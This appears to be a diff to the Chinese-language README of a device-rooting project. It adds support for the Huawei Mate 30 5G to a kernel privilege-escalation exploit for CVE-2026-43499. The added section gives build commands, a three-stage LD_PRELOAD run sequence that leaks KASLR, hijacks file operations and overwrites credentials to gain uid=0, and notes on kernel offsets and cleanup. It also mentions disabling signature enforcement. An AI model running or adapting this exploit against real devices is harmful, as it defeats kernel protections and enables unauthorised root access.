@@ -2,10 +2,69 @@
 
 > **HUAWEI Mate 30 Pro 4G (LIO-AL00) · HarmonyOS 4.2.0.136 · Linux 5.10.43 · aarch64**
 > 基于 [CVE-2026-43499](https://github.com/Linuxoid-cn/CVE-2026-43499-Poc-Analysis) 的内核提权适配 + Magisk live 安装
+> 另支持 **Mate 30 5G（TAS-AN00）** —— 见下方[TAS-AN00 支持](#tas-an00mate-30-5g支持)
 
 <p align="center">
   <b>一键提权 · uid=0 · Magisk · Zygisk · LSPosed</b>
 </p>
+
+---
+
+## TAS-AN00（Mate 30 5G）支持
+
+> 2026-11-29 新增。适用机型：**HUAWEI TAS-AN00（Mate 30 5G）**，`4.2.0.136(C00E136R7P4)`，
+> 内核 `5.10.43`（构建于 `Tue Sep 16 10:48:12 CST 2025`）。
+
+| 项目 | 状态 |
+|---|---|
+| 内核提权 | ✅ `hvc3: redirect live` + `root=1` |
+| su / Magisk live | ✅ `31.1:MAGISK:R`，`su -c id` → `uid=0(root)` |
+| 管理器 | ✅ 官方 31.1 APK 正常 |
+| Zygisk | ❌ 该机型未启用（`/debug_ramdisk/.magisk/zygisk` 不存在） |
+
+### 构建
+
+```bash
+cd lion-port
+bash build_tas.sh                     # NDK 28.2 + API 35
+# 产物: build/TAS-AN00/bin/{cve-2026-43499, cve-exp64, hu}
+```
+
+构建时必须带 `-DTARGET_HEADER_PATH='"targets/TAS-AN00/target.h"'`（`build_tas.sh` 已包含），
+否则会静默编译进 LIO-AL00 的偏移。
+
+### 运行（三段式，逐段验证）
+
+```bash
+# 1) 只验证 KASLR 泄漏（零副作用）
+LD_PRELOAD=/data/local/tmp/cve.bin EXP_LOG=1 SLIDE_ONLY=1 /system/bin/true
+
+# 2) 只读诊断（劫持 fops 但不改 cred）
+LD_PRELOAD=/data/local/tmp/cve.bin EXP_LOG=1 DIAG_READ=1 /system/bin/true
+
+# 3) 完整提权（拿到 relay 后，用 hu 装 Magisk）
+LD_PRELOAD=/data/local/tmp/cve.bin EXP_LOG=1 ROOTSVC=1 SVC_SID=73 \
+  SVC_FINAL_INIT=1 SVC_CTX_NAME=off EXPLOIT_ATTEMPTS=8 SVC_PERM=1 \
+  SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 /system/bin/true
+```
+
+> payload 请用 `.bin` 而不是 `.so`：该机型会清理 `/data/local/tmp` 下的 `.so` 文件。
+> 每轮之间必须重启，否则 boot_id 被写脏，ashmem 路径失效（`open` 返回 ENOENT）。
+
+### 清理
+
+`cleanup_tas.bat` 为两段式清理：趁 root 存活删除 `/data/adb`、卸载管理器、清空
+`/data/local/tmp`，再重启清除内核态残留（伪 permissive、`panic_on_oops=0`、`sig_enforce=0`）。
+注意 `/data/adb` 是 root 所有，**重启后再清就清不掉了**。
+
+### 偏移来源
+
+`lion-port/src/targets/TAS-AN00/target.h` 的全部常量由本机 `BOOT.img` 反推：
+解压内核 → `vmlinux-to-elf` → 206418 个符号，基址 `ffffffc010000000`，并与真机实测交叉验证。
+共 32 项与 LIO-AL00 不同（`init_cred` +8、`ashmem_misc` +0x640、P0 物理模型不同等），
+结构体偏移跨机型通用。详见 [docs/TAS-AN00-移植记录.md](docs/TAS-AN00-移植记录.md)。
+
+**不要跨 build 借用 `.data` 偏移**：同一机型不同固件版本也会错位，在 `panic_on_oops=y` 的内核上错一位就是重启。
 
 ---
 
